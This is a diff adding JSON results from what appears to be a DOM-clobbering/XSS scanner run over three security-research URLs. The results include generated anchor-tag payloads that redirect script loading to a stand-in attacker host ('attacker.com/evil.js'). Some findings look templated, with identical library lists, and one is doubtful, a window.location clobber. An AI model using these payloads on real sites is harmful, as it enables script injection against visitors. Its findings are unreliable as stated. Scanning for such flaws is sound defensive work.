+      "findings_count": 3,
+      "confirmed_patterns": 3,
+      "findings": [
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window._wpemojiSettings",
+          "sink": ".src=",
+          "source_line": 2,
+          "sink_line": 3,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://buer.haus/2024/02/23/go-go-xss-gadgets-chaining-a-dom-clobbering-exploit-in-the-wild/#inline-0"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "Window.document",
+          "sink": ".src=",
+          "source_line": 2,
+          "sink_line": 4,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://buer.haus/wp-includes/js/jquery/jquery.js?ver=1.12.4"
+        },
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "Window.document",
+          "sink": ".src=",
+          "source_line": 4,
+          "sink_line": 5,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://ajax.googleapis.com/ajax/libs/jquery/1.9.1/jquery.min.js"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"_wpemojiSettings\"></a><a id=\"_wpemojiSettings\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window._wpemojiSettings",
+          "confidence": 0.85
+        },
+        {
+          "html": "<a id=\"config\"></a><a id=\"config\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.config",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "gist.github.com/terjanq/e2198440c4fdfbdec43e921b600d4a1d#recaptcha-for-the-rescue",
+      "normalized_url": "https://gist.github.com/terjanq/e2198440c4fdfbdec43e921b600d4a1d#recaptcha-for-the-rescue",
+      "scan_level": "deep",
+      "timestamp": "2025-12-01T15:38:56.326459",
+      "duration_seconds": 2.01,
+      "risk_score": 40,
+      "risk_level": "MEDIUM",
+      "recommendation": "MANUAL_REVIEW",
+      "findings_count": 1,
+      "confirmed_patterns": 1,
+      "findings": [
+        {
+          "pattern": "windowConfig_to_scriptSrc",
+          "source": "window.location",
+          "sink": ".src=",
+          "source_line": 1,
+          "sink_line": 1,
+          "weight": 40,
+          "is_confirmed": true,
+          "cves": [],
+          "libraries": [
+            "etracker",
+            "analytics"
+          ],
+          "file": "https://github.githubassets.com/assets/wp-runtime-969211d92541.js"
+        }
+      ],
+      "exploits": [
+        {
+          "html": "<a id=\"location\"></a><a id=\"location\" name=\"url\" href=\"https://attacker.com/evil.js\"></a>",
+          "type": "XSS",
+          "description": "Clobber window.location",
+          "confidence": 0.85
+        }
+      ],
+      "deep_scan_needed": true,
+      "deep_scan_result": {
+        "status": "integration_pending",
+        "hulk_path": "../TheHulk",
+        "message": "Use TheHulk directly for confirmed deep analysis"
+      },
+      "error": null,
+      "error_type": null
+    },
+    {
+      "url": "wizer-ctf.com/writeups/ctf14.html",
+      "normalized_url": "https://wizer-ctf.com/writeups/ctf14.html",
+      "scan_level": "fast",
+      "timestamp": "2025-12-01T15:38:54.320041",
+      "duration_seconds": 0.25,
+      "risk_score": 0,
+      "risk_level": "NONE",
+      "recommendation": "LIKELY_SAFE",
+      "findings_count": 0,
+      "confirmed_patterns": 0,
+      "findings": [],
+      "exploits": [],
+      "deep_scan_needed": false,
+      "deep_scan_result": null,
+      "error": null,
+      "error_type": null
+    }
+  ]
+}
